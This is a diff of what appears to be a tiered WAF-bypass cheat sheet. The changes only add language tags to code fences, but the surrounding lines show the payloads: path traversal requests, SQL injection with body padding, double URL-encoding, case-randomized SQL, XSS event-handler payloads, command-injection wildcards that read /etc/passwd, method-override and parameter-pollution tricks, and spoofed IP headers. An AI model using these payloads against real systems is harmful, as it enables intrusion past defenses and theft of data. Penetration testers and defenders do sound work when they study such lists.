@@ -16,7 +16,7 @@ intra-segment whitespace + treat `\` as separator → real traversal.
 **Applicability**: CSPT (highest value — try first), path traversal, LFI, SSRF
 via redirect.
 
-```
+```text
 # Single traversal
 GET /viewpost/%2f%2e%09%2e%5c HTTP/1.1
 
@@ -53,7 +53,7 @@ payload past inspection window.
 
 **URL-encoded:**
 
-```
+```text
 padding=AAAAAA...256KB...AAAAAA&username=admin&password=%27+OR+1%3D1--
 ```
 
@@ -72,7 +72,7 @@ If server returns 413: binary search between WAF limit and server max body size.
 
 ## Tier 2: Encoding Variations
 
-```
+```sql
 # Double URL encode (bypasses many WAFs)
 '  →  %2527    "  →  %2522    <  →  %253C    /  →  %252F
 
@@ -101,7 +101,7 @@ SELECT CHAR(97)+CHAR(100)+CHAR(109)+CHAR(105)+CHAR(110)  -- 'admin'
 
 **SQL:**
 
-```
+```sql
 # Case randomization
 SeLeCt * FrOm users WhErE id=1
 
@@ -117,7 +117,7 @@ SELECT%09*%09FROM  (tab)    SELECT%0A*%0AFROM  (newline)
 
 **XSS event handlers not in WAF rulesets:**
 
-```
+```text
 ontoggle        <details open ontoggle=alert(1)>
 onpointerover   <div onpointerover=alert(1)>x</div>
 onanimationend  <style>@keyframes x{}</style><div style="animation:x" onanimationend=alert(1)>
@@ -127,7 +127,7 @@ onscrollend     <div style="overflow:auto;height:1px" onscrollend=alert(1)><br><
 
 **Command injection:**
 
-```
+```bash
 # Wildcards
 cat /et?/pa??wd
 
@@ -148,7 +148,7 @@ tac, nl, sort, xxd, base64 (all read /etc/passwd)
 
 ## Tier 4: Content-Type Manipulation
 
-```
+```text
 Content-Type: application/x-www-form-urlencoded    (if WAF expects JSON)
 Content-Type: multipart/form-data; boundary=----x
 Content-Type: text/plain
@@ -163,7 +163,7 @@ Content-Type: application/x-www-form-urlencoded; charset=invalid  (may skip insp
 
 ## Tier 5: HTTP Method Override
 
-```
+```sql
 X-HTTP-Method-Override: PUT
 X-Original-URL: /admin
 POST /endpoint?_method=DELETE
@@ -200,7 +200,7 @@ chunked` (space before colon), `Transfer-encoding: chunked` (lowercase),
 
 ## Tier 7: HTTP Parameter Pollution (HPP)
 
-```
+```text
 username=admin&username=admin' OR 1=1--
 ```
 
@@ -219,7 +219,7 @@ PHP/Django/Rails).
 
 ## Tier 8: Header-Based IP/UA Spoofing
 
-```
+```text
 X-Forwarded-For: 127.0.0.1
 X-Real-IP: 127.0.0.1
 X-Client-IP: 127.0.0.1
@@ -234,7 +234,7 @@ X-Forwarded-For: 10.0.0.1
 
 ## Tier 9: Protocol-Level Evasion
 
-```
+```text
 # HTTP/2
 ccurl h2check GET <url>
 
